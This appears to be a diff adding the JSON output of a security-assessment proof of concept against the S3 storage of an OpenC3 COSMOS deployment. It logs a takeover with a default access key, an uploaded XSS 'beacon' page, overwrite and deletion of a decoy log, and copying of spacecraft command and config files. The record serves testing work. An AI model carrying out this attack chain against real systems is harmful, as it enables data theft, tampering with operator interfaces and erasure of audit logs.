@@ -1,0 +1,298 @@
+{
+  "poc_id": "POC-11",
+  "finding_id": "C-03+C-10",
+  "name": "S3 bucket takeover + log deletion",
+  "mitre": [
+    "T1078.001",
+    "T1530",
+    "T1485",
+    "T1565.001",
+    "T1554",
+    "T1070.002"
+  ],
+  "sparta": [
+    "EXF-0003.02",
+    "IMP-0004",
+    "IMP-0001",
+    "EX-0012.01"
+  ],
+  "started": "2026-04-23T10:22:48.150124",
+  "endpoint": "http://172.18.0.7:9000",
+  "mode": "attack",
+  "buckets": [
+    ".iam",
+    "config",
+    "logs",
+    "tools"
+  ],
+  "inventory": {
+    ".iam": {
+      "error": "An error occurred (InvalidBucketName) when calling the ListObjectsV2 operation: The specified bucket is not valid.",
+      "versioning_err": "An error occurred (InvalidBucketName) when calling the GetBucketVersioning operation: The specified bucket is not valid.",
+      "object_lock": "disabled (InvalidBucketName)"
+    },
+    "config": {
+      "count": 188,
+      "size": 22427211,
+      "samples": [
+        {
+          "key": "DEFAULT/microservices/DEFAULT__COMMANDLOG__EXAMPLE/example_target.rb",
+          "size": 4322,
+          "modified": "2026-04-23T01:24:45+00:00"
+        },
+        {
+          "key": "DEFAULT/microservices/DEFAULT__COMMANDLOG__TEMPLATED/scpi_target.rb",
+          "size": 2488,
+          "modified": "2026-04-23T01:24:45+00:00"
+        },
+        {
+          "key": "DEFAULT/microservices/DEFAULT__DECOM__EXAMPLE/example_target.rb",
+          "size": 4322,
+          "modified": "2026-04-23T01:24:45+00:00"
+        },
+        {
+          "key": "DEFAULT/microservices/DEFAULT__DECOM__TEMPLATED/scpi_target.rb",
+          "size": 2488,
+          "modified": "2026-04-23T01:24:45+00:00"
+        },
+        {
+          "key": "DEFAULT/microservices/DEFAULT__PACKETLOG__EXAMPLE/example_target.rb",
+          "size": 4322,
+          "modified": "2026-04-23T01:24:45+00:00"
+        },
+        {
+          "key": "DEFAULT/microservices/DEFAULT__PACKETLOG__TEMPLATED/scpi_target.rb",
+          "size": 2488,
+          "modified": "2026-04-23T01:24:45+00:00"
+        },
+        {
+          "key": "DEFAULT/microservices/DEFAULT__TSDB__EXAMPLE/example_target.rb",
+          "size": 4322,
+          "modified": "2026-04-23T01:24:45+00:00"
+        },
+        {
+          "key": "DEFAULT/microservices/DEFAULT__TSDB__TEMPLATED/scpi_target.rb",
+          "size": 2488,
+          "modified": "2026-04-23T01:24:45+00:00"
+        },
+        {
+          "key": "DEFAULT/microservices/DEFAULT__USER__OPENC3-EXAMPLE/example_target.rb",
+          "size": 4322,
+          "modified": "2026-04-23T01:24:45+00:00"
+        },
+        {
+          "key": "DEFAULT/microservices/DEFAULT__USER__OPENC3-TEMPLATED/scpi_target.rb",
+          "size": 2488,
+          "modified": "2026-04-23T01:24:45+00:00"
+        }
+      ],
+      "versioning_err": "An error occurred (VersioningNotConfigured) when calling the GetBucketVersioning operation: Versioning has not been configured for the gateway.",
+      "object_lock": "disabled (ObjectLockConfigurationNotFoundError)"
+    },
+    "logs": {
+      "count": 178,
+      "size": 137532730,
+      "samples": [
+        {
+          "key": "DEFAULT/raw_logs/cmd/INST/20260423/20260423012520300904213__20260423013450121645101__DEFAULT__INST__ALL__rt__raw.bin.gz",
+          "size": 450,
+          "modified": "2026-04-23T01:35:21+00:00"
+        },
+        {
+          "key": "DEFAULT/raw_logs/cmd/INST/20260423/20260423013529124031495__20260423013958124840621__DEFAULT__INST__ALL__rt__raw.bin.gz",
+          "size": 412,
+          "modified": "2026-04-23T01:50:38+00:00"
+        },
+        {
+          "key": "DEFAULT/raw_logs/cmd/INST/20260423/20260423015043987475851__20260423020032293231687__DEFAULT__INST__ALL__rt__raw.bin.gz",
+          "size": 430,
+          "modified": "2026-04-23T02:00:50+00:00"
+        },
+        {
+          "key": "DEFAULT/raw_logs/cmd/INST/20260423/20260423020111293991925__20260423020814293447544__DEFAULT__INST__ALL__rt__raw.bin.gz",
+          "size": 450,
+          "modified": "2026-04-23T02:15:25+00:00"
+        },
+        {
+          "key": "DEFAULT/raw_logs/cmd/INST2/20260423/20260423012520152281000__20260423013450026964000__DEFAULT__INST2__ALL__rt__raw.bin.gz",
+          "size": 451,
+          "modified": "2026-04-23T01:35:21+00:00"
+        },
+        {
+          "key": "DEFAULT/raw_logs/cmd/INST2/20260423/20260423013529032003000__20260423013958024510000__DEFAULT__INST2__ALL__rt__raw.bin.gz",
+          "size": 412,
+          "modified": "2026-04-23T01:50:38+00:00"
+        },
+        {
+          "key": "DEFAULT/raw_logs/cmd/INST2/20260423/20260423015043904815000__20260423020032210180000__DEFAULT__INST2__ALL__rt__raw.bin.gz",
+          "size": 432,
+          "modified": "2026-04-23T02:00:50+00:00"
+        },
+        {
+          "key": "DEFAULT/raw_logs/cmd/INST2/20260423/20260423020111200324000__20260423020814196957000__DEFAULT__INST2__ALL__rt__raw.bin.gz",
+          "size": 451,
+          "modified": "2026-04-23T02:15:26+00:00"
+        },
+        {
+          "key": "DEFAULT/raw_logs/tlm/INST/20260423/20260423012514291689000__20260423013020914567000__DEFAULT__INST__ALL__rt__raw.bin.gz",
+          "size": 5959100,
+          "modified": "2026-04-23T01:30:21+00:00"
+        },
+        {
+          "key": "DEFAULT/raw_logs/tlm/INST/20260423/20260423013021014567000__20260423013521214567000__DEFAULT__INST__ALL__rt__raw.bin.gz",
+          "size": 11646626,
+          "modified": "2026-04-23T01:35:21+00:00"
+        }
+      ],
+      "versioning_err": "An error occurred (VersioningNotConfigured) when calling the GetBucketVersioning operation: Versioning has not been configured for the gateway.",
+      "object_lock": "disabled (ObjectLockConfigurationNotFoundError)"
+    },
+    "tools": {
+      "count": 2500,
+      "size": 74413043,
+      "samples": [
+        {
+          "key": "admin/ArrayWidget-D2UrA5Db-92223b8fd1a9f9cd9ecf.js",
+          "size": 2751,
+          "modified": "2026-04-02T03:34:07+00:00"
+        },
+        {
+          "key": "admin/ArrayplotWidget-CDNRxI2F-fc57713d80ec9853bbcb.js",
+          "size": 3425,
+          "modified": "2026-04-02T03:34:07+00:00"
+        },
+        {
+          "key": "admin/BarColumn-nSFR2LZF-4adbffc3d360d806983a.js",
+          "size": 3731,
+          "modified": "2026-04-02T03:34:07+00:00"
+        },
+        {
+          "key": "admin/BlockWidget-C-WB0Q2m-9ba184978d712899be75.js",
+          "size": 3017,
+          "modified": "2026-04-02T03:34:07+00:00"
+        },
+        {
+          "key": "admin/ButtonWidget-rS7sVb7m-bc965ab9810b64890749.js",
+          "size": 9859,
+          "modified": "2026-04-02T03:34:07+00:00"
+        },
+        {
+          "key": "admin/CanvasWidget-DuWolVCW-18ffa3e721d078d2f761.js",
+          "size": 1169,
+          "modified": "2026-04-02T03:34:07+00:00"
+        },
+        {
+          "key": "admin/CanvasdotWidget-B42YizA1-83a458c13d352a84703b.js",
+          "size": 535,
+          "modified": "2026-04-02T03:34:07+00:00"
+        },
+        {
+          "key": "admin/CanvasimageWidget-DMHdDTSs-dc266c442e67446107a7.js",
+          "size": 1501,
+          "modified": "2026-04-02T03:34:07+00:00"
+        },
+        {
+          "key": "admin/CanvasimagevalueWidget-ns-5S1HA-ef5b179815ea52bf534b.js",
+          "size": 2651,
+          "modified": "2026-04-02T03:34:07+00:00"
+        },
+        {
+          "key": "admin/CanvaslabelWidget-DElES3gU-fcb2d2956a86e12495da.js",
+          "size": 616,
+          "modified": "2026-04-02T03:34:07+00:00"
+        }
+      ],
+      "versioning_err": "An error occurred (VersioningNotConfigured) when calling the GetBucketVersioning operation: Versioning has not been configured for the gateway.",
+      "object_lock": "disabled (ObjectLockConfigurationNotFoundError)"
+    }
+  },
+  "poisoned": {
+    "bucket": "tools",
+    "key": "poc11/poisoned_beacon.html",
+    "etag": "\"eb0d405f846efe60ebbef7f52a3ca125\"",
+    "sha256": "10deaa68b4c6c87161a4ebbb5c513e60330ebf7fec29723292b30a6be1227315"
+  },
+  "real_log_sample_key": "DEFAULT/raw_logs/cmd/INST/20260423/20260423012520300904213__20260423013450121645101__DEFAULT__INST__ALL__rt__raw.bin.gz",
+  "worm_test": {
+    "decoy_key": "poc11_decoy_log_102248.bin",
+    "overwrite_ok": true,
+    "delete_ok": true,
+    "finding": "C-10 confirmed: no object-lock / versioning prevented overwrite/delete"
+  },
+  "exfiltrated": {
+    "count": 20,
+    "dir": "poc_results/poc11_exfil"
+  },
+  "success": true,
+  "log": [
+    "[2026-04-23 10:22:48.150] POC-11 (C-03/C-10) — Versitygw/Minio bucket takeover",
+    "[2026-04-23 10:22:48.150] Endpoint: http://172.18.0.7:9000  AccessKey: openc3bucket",
+    "[2026-04-23 10:22:48.181] ================================================================",
+    "[2026-04-23 10:22:48.181] PHASE A — S3 authentication probe",
+    "[2026-04-23 10:22:48.181] ================================================================",
+    "[2026-04-23 10:22:48.184] [+] list_buckets -> 4 buckets: ['.iam', 'config', 'logs', 'tools']",
+    "[2026-04-23 10:22:48.184] \n================================================================",
+    "[2026-04-23 10:22:48.184] PHASE B — Enumerate buckets + object inventory",
+    "[2026-04-23 10:22:48.184] ================================================================",
+    "[2026-04-23 10:22:48.189] [-] .iam list failed: An error occurred (InvalidBucketName) when calling the ListObjectsV2 operation: The specified bucket is not valid.",
+    "[2026-04-23 10:22:48.203] [+] config          188 objects     21901.6 KiB",
+    "[2026-04-23 10:22:48.203]          4322 B  DEFAULT/microservices/DEFAULT__COMMANDLOG__EXAMPLE/example_target.rb",
+    "[2026-04-23 10:22:48.203]          2488 B  DEFAULT/microservices/DEFAULT__COMMANDLOG__TEMPLATED/scpi_target.rb",
+    "[2026-04-23 10:22:48.203]          4322 B  DEFAULT/microservices/DEFAULT__DECOM__EXAMPLE/example_target.rb",
+    "[2026-04-23 10:22:48.203]          2488 B  DEFAULT/microservices/DEFAULT__DECOM__TEMPLATED/scpi_target.rb",
+    "[2026-04-23 10:22:48.203]          4322 B  DEFAULT/microservices/DEFAULT__PACKETLOG__EXAMPLE/example_target.rb",
+    "[2026-04-23 10:22:48.214] [+] logs            178 objects    134309.3 KiB",
+    "[2026-04-23 10:22:48.214]           450 B  DEFAULT/raw_logs/cmd/INST/20260423/20260423012520300904213__20260423013450121645101__DEFAULT__INST__ALL__rt__raw.bin.gz",
+    "[2026-04-23 10:22:48.214]           412 B  DEFAULT/raw_logs/cmd/INST/20260423/20260423013529124031495__20260423013958124840621__DEFAULT__INST__ALL__rt__raw.bin.gz",
+    "[2026-04-23 10:22:48.214]           430 B  DEFAULT/raw_logs/cmd/INST/20260423/20260423015043987475851__20260423020032293231687__DEFAULT__INST__ALL__rt__raw.bin.gz",
+    "[2026-04-23 10:22:48.214]           450 B  DEFAULT/raw_logs/cmd/INST/20260423/20260423020111293991925__20260423020814293447544__DEFAULT__INST__ALL__rt__raw.bin.gz",
+    "[2026-04-23 10:22:48.214]           451 B  DEFAULT/raw_logs/cmd/INST2/20260423/20260423012520152281000__20260423013450026964000__DEFAULT__INST2__ALL__rt__raw.bin.gz",
+    "[2026-04-23 10:22:48.322] [+] tools          2500 objects     72669.0 KiB",
+    "[2026-04-23 10:22:48.322]          2751 B  admin/ArrayWidget-D2UrA5Db-92223b8fd1a9f9cd9ecf.js",
+    "[2026-04-23 10:22:48.322]          3425 B  admin/ArrayplotWidget-CDNRxI2F-fc57713d80ec9853bbcb.js",
+    "[2026-04-23 10:22:48.322]          3731 B  admin/BarColumn-nSFR2LZF-4adbffc3d360d806983a.js",
+    "[2026-04-23 10:22:48.322]          3017 B  admin/BlockWidget-C-WB0Q2m-9ba184978d712899be75.js",
+    "[2026-04-23 10:22:48.322]          9859 B  admin/ButtonWidget-rS7sVb7m-bc965ab9810b64890749.js",
+    "[2026-04-23 10:22:48.324] [+] .iam object-lock DISABLED (code=InvalidBucketName) — C-10 holds",
+    "[2026-04-23 10:22:48.325] [+] config object-lock DISABLED (code=ObjectLockConfigurationNotFoundError) — C-10 holds",
+    "[2026-04-23 10:22:48.326] [+] logs object-lock DISABLED (code=ObjectLockConfigurationNotFoundError) — C-10 holds",
+    "[2026-04-23 10:22:48.327] [+] tools object-lock DISABLED (code=ObjectLockConfigurationNotFoundError) — C-10 holds",
+    "[2026-04-23 10:22:48.327] \n================================================================",
+    "[2026-04-23 10:22:48.327] PHASE C — Poison tools bucket (XSS into COSMOS UI)",
+    "[2026-04-23 10:22:48.327] ================================================================",
+    "[2026-04-23 10:22:48.328] [+] PUT s3://tools/poc11/poisoned_beacon.html (459 B)",
+    "[2026-04-23 10:22:48.329]     etag=\"eb0d405f846efe60ebbef7f52a3ca125\" ctype=text/html",
+    "[2026-04-23 10:22:48.329] [*] Reach it via Traefik: http://127.0.0.1:2900/tools/poc11/poisoned_beacon.html",
+    "[2026-04-23 10:22:48.329] \n================================================================",
+    "[2026-04-23 10:22:48.329] PHASE D — Delete / overwrite log objects (C-10 WORM absence)",
+    "[2026-04-23 10:22:48.329] ================================================================",
+    "[2026-04-23 10:22:48.330] [+] planted decoy log: logs/poc11_decoy_log_102248.bin (512 B)",
+    "[2026-04-23 10:22:48.331] [+] OVERWROTE logs/poc11_decoy_log_102248.bin — versioning/lock would have blocked this",
+    "[2026-04-23 10:22:48.332] [+] DELETED logs/poc11_decoy_log_102248.bin",
+    "[2026-04-23 10:22:48.333] [*] real-log sample: logs/DEFAULT/raw_logs/cmd/INST/20260423/20260423012520300904213__20260423013450121645101__DEFAULT__INST__ALL__rt__raw.bin.gz  size=450 etag=\"8fea157e5ea5ea07a776cc2a28f3d4f0\"  — attacker could delete at will",
+    "[2026-04-23 10:22:48.333] \n================================================================",
+    "[2026-04-23 10:22:48.333] PHASE E — Exfiltrate /config bucket samples",
+    "[2026-04-23 10:22:48.333] ================================================================",
+    "[2026-04-23 10:22:48.342]   [exfil] config/DEFAULT/microservices/DEFAULT__COMMANDLOG__EXAMPLE/example_target.rb -> DEFAULT__microservices__DEFAULT__COMMANDLOG__EXAMPLE__example_target.rb (4322 B) preview=b'# encoding: ascii-8bit  # Copyright 2022 Ball Aerospace & Te'",
+    "[2026-04-23 10:22:48.343]   [exfil] config/DEFAULT/microservices/DEFAULT__COMMANDLOG__TEMPLATED/scpi_target.rb -> DEFAULT__microservices__DEFAULT__COMMANDLOG__TEMPLATED__scpi_target.rb (2488 B) preview=b'# encoding: ascii-8bit  # Copyright 2022 Ball Aerospace & Te'",
+    "[2026-04-23 10:22:48.343]   [exfil] config/DEFAULT/microservices/DEFAULT__DECOM__EXAMPLE/example_target.rb -> DEFAULT__microservices__DEFAULT__DECOM__EXAMPLE__example_target.rb (4322 B) preview=b'# encoding: ascii-8bit  # Copyright 2022 Ball Aerospace & Te'",
+    "[2026-04-23 10:22:48.344]   [exfil] config/DEFAULT/microservices/DEFAULT__DECOM__TEMPLATED/scpi_target.rb -> DEFAULT__microservices__DEFAULT__DECOM__TEMPLATED__scpi_target.rb (2488 B) preview=b'# encoding: ascii-8bit  # Copyright 2022 Ball Aerospace & Te'",
+    "[2026-04-23 10:22:48.345]   [exfil] config/DEFAULT/microservices/DEFAULT__PACKETLOG__EXAMPLE/example_target.rb -> DEFAULT__microservices__DEFAULT__PACKETLOG__EXAMPLE__example_target.rb (4322 B) preview=b'# encoding: ascii-8bit  # Copyright 2022 Ball Aerospace & Te'",
+    "[2026-04-23 10:22:48.345]   [exfil] config/DEFAULT/microservices/DEFAULT__PACKETLOG__TEMPLATED/scpi_target.rb -> DEFAULT__microservices__DEFAULT__PACKETLOG__TEMPLATED__scpi_target.rb (2488 B) preview=b'# encoding: ascii-8bit  # Copyright 2022 Ball Aerospace & Te'",
+    "[2026-04-23 10:22:48.346]   [exfil] config/DEFAULT/microservices/DEFAULT__TSDB__EXAMPLE/example_target.rb -> DEFAULT__microservices__DEFAULT__TSDB__EXAMPLE__example_target.rb (4322 B) preview=b'# encoding: ascii-8bit  # Copyright 2022 Ball Aerospace & Te'",
+    "[2026-04-23 10:22:48.348]   [exfil] config/DEFAULT/microservices/DEFAULT__TSDB__TEMPLATED/scpi_target.rb -> DEFAULT__microservices__DEFAULT__TSDB__TEMPLATED__scpi_target.rb (2488 B) preview=b'# encoding: ascii-8bit  # Copyright 2022 Ball Aerospace & Te'",
+    "[2026-04-23 10:22:48.349]   [exfil] config/DEFAULT/microservices/DEFAULT__USER__OPENC3-EXAMPLE/example_target.rb -> DEFAULT__microservices__DEFAULT__USER__OPENC3-EXAMPLE__example_target.rb (4322 B) preview=b'# encoding: ascii-8bit  # Copyright 2022 Ball Aerospace & Te'",
+    "[2026-04-23 10:22:48.350]   [exfil] config/DEFAULT/microservices/DEFAULT__USER__OPENC3-TEMPLATED/scpi_target.rb -> DEFAULT__microservices__DEFAULT__USER__OPENC3-TEMPLATED__scpi_target.rb (2488 B) preview=b'# encoding: ascii-8bit  # Copyright 2022 Ball Aerospace & Te'",
+    "[2026-04-23 10:22:48.351]   [exfil] config/DEFAULT/target_archives/CFS/CFS_current.zip -> DEFAULT__target_archives__CFS__CFS_current.zip (3148 B) preview=b'PK\\x03\\x04\\x14\\x00\\x00\\x00\\x00\\x00n\\x1e\\x82\\\\\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x04\\x00\\x00\\x00CFS/PK\\x03\\x04\\x14\\x00\\x00\\x00\\x00\\x00n\\x1e\\x82\\\\\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00'",
+    "[2026-04-23 10:22:48.352]   [exfil] config/DEFAULT/target_archives/CFS/CFS_d62df7289fac199cc1fe4fd673354d5b3d347cd35fec79664d2048a021b29f4f.zip -> DEFAULT__target_archives__CFS__CFS_d62df7289fac199cc1fe4fd673354d5b3d347cd35fec79664d2048a021b29f4f.zip (3148 B) preview=b'PK\\x03\\x04\\x14\\x00\\x00\\x00\\x00\\x00n\\x1e\\x82\\\\\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x04\\x00\\x00\\x00CFS/PK\\x03\\x04\\x14\\x00\\x00\\x00\\x00\\x00n\\x1e\\x82\\\\\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00'",
+    "[2026-04-23 10:22:48.352]   [exfil] config/DEFAULT/target_archives/EXAMPLE/EXAMPLE_31e44aeeb2700ba2c6286c0aa74764bcbff833b5736a0008fbe53b30219488d9.zip -> DEFAULT__target_archives__EXAMPLE__EXAMPLE_31e44aeeb2700ba2c6286c0aa74764bcbff833b5736a0008fbe53b30219488d9.zip (1779 B) preview=b'PK\\x03\\x04\\x14\\x00\\x00\\x00\\x00\\x00\\x16\\x0b\\x97\\\\\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x08\\x00\\x00\\x00EXAMPLE/PK\\x03\\x04\\x14\\x00\\x00\\x00\\x00\\x00\\x16\\x0b\\x97\\\\\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00'",
+    "[2026-04-23 10:22:48.353]   [exfil] config/DEFAULT/target_archives/EXAMPLE/EXAMPLE_current.zip -> DEFAULT__target_archives__EXAMPLE__EXAMPLE_current.zip (1779 B) preview=b'PK\\x03\\x04\\x14\\x00\\x00\\x00\\x00\\x00\\x16\\x0b\\x97\\\\\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x08\\x00\\x00\\x00EXAMPLE/PK\\x03\\x04\\x14\\x00\\x00\\x00\\x00\\x00\\x16\\x0b\\x97\\\\\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00'",
+    "[2026-04-23 10:22:48.354]   [exfil] config/DEFAULT/target_archives/SYSTEM/SYSTEM_1263300fab8263afb221a5d0e3bd1c45261e60ba023c0c5af6313f900d8e4caf.zip -> DEFAULT__target_archives__SYSTEM__SYSTEM_1263300fab8263afb221a5d0e3bd1c45261e60ba023c0c5af6313f900d8e4caf.zip (6628 B) preview=b'PK\\x03\\x04\\x14\\x00\\x00\\x00\\x00\\x00\\x16\\x0b\\x97\\\\\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x07\\x00\\x00\\x00SYSTEM/PK\\x03\\x04\\x14\\x00\\x00\\x00\\x00\\x00\\x16\\x0b\\x97\\\\\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00'",
+    "[2026-04-23 10:22:48.355]   [exfil] config/DEFAULT/target_archives/SYSTEM/SYSTEM_current.zip -> DEFAULT__target_archives__SYSTEM__SYSTEM_current.zip (6628 B) preview=b'PK\\x03\\x04\\x14\\x00\\x00\\x00\\x00\\x00\\x16\\x0b\\x97\\\\\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x07\\x00\\x00\\x00SYSTEM/PK\\x03\\x04\\x14\\x00\\x00\\x00\\x00\\x00\\x16\\x0b\\x97\\\\\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00'",
+    "[2026-04-23 10:22:48.356]   [exfil] config/DEFAULT/target_archives/TEMPLATED/TEMPLATED_4ae73b8515e1f2c5b7fdd6a68e3153371879bd75dce4d92c39e55b88de0183e0.zip -> DEFAULT__target_archives__TEMPLATED__TEMPLATED_4ae73b8515e1f2c5b7fdd6a68e3153371879bd75dce4d92c39e55b88de0183e0.zip (2296 B) preview=b'PK\\x03\\x04\\x14\\x00\\x00\\x00\\x00\\x00\\x16\\x0b\\x97\\\\\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00 \\x00\\x00\\x00TEMPLATED/PK\\x03\\x04\\x14\\x00\\x00\\x00\\x00\\x00\\x16\\x0b\\x97\\\\\\x00\\x00\\x00\\x00\\x00\\x00'",
+    "[2026-04-23 10:22:48.356]   [exfil] config/DEFAULT/target_archives/TEMPLATED/TEMPLATED_current.zip -> DEFAULT__target_archives__TEMPLATED__TEMPLATED_current.zip (2296 B) preview=b'PK\\x03\\x04\\x14\\x00\\x00\\x00\\x00\\x00\\x16\\x0b\\x97\\\\\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00 \\x00\\x00\\x00TEMPLATED/PK\\x03\\x04\\x14\\x00\\x00\\x00\\x00\\x00\\x16\\x0b\\x97\\\\\\x00\\x00\\x00\\x00\\x00\\x00'",
+    "[2026-04-23 10:22:48.358]   [exfil] config/DEFAULT/targets/CFS/cmd_tlm/cfs_cmds.txt -> DEFAULT__targets__CFS__cmd_tlm__cfs_cmds.txt (1796 B) preview=b'COMMAND CFS NOOP BIG_ENDIAN \"NOOP Command\"   # cFS primary h'",
+    "[2026-04-23 10:22:48.359]   [exfil] config/DEFAULT/targets/CFS/cmd_tlm/cfs_tlm.txt -> DEFAULT__targets__CFS__cmd_tlm__cfs_tlm.txt (913 B) preview=b'TELEMETRY CFS HK BIG_ENDIAN \"housekeeping telemetry\"   #    '",
+    "[2026-04-23 10:22:48.359] [+] exfiltrated 20 config objects to poc_results/poc11_exfil"
+  ]
+}
